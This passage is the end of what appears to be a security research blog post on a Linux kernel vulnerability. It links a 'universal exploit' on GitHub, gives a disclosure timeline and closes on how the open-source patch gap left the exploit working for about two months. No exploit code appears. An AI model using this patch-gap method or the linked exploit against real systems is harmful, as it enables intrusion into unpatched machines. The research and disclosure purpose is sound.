+{%youtube tjbp4Mtfo8w %} You can find the complete universal exploit in our [GitHub](https://github.com/otter-sec/OtterRoot/blob/master/universal/exploit.c).
+
+## Disclosure timeline
+
+- March 21st – Patch made public
+- March 23rd – Scrolled through commits and found the bug fix.
+- March 24th – Wrote KernelCTF exploit
+- March 26th – Wrote Universal exploit
+- May 23rd – Patch landed on Ubuntu and Debian
+
+Note that the universal exploit was alive for roughly 2 months against popular distros.
+
+## Conclusion
+
+In this post, I have discussed how a bug fixed by a commit freshly made public can be used to exploit the latest stable releases of the kernel and maintain 0day-like primitives for an extended period. I’ve also discussed two different paths to exploit the vulnerability: one that I used to exploit the KernelCTF instance and retrieve the flag and a second one that I used to craft a universal exploit binary that works stably in all tested targets without needing to be adapted or even recompiled.
+
+What we have observed is not novel; despite the efforts and progress made by the Linux community to improve kernel security, it’s been made evident that the supply of exploitable bugs is still virtually unlimited and that the open-source patch gap is long enough to maintain capabilities that are live.
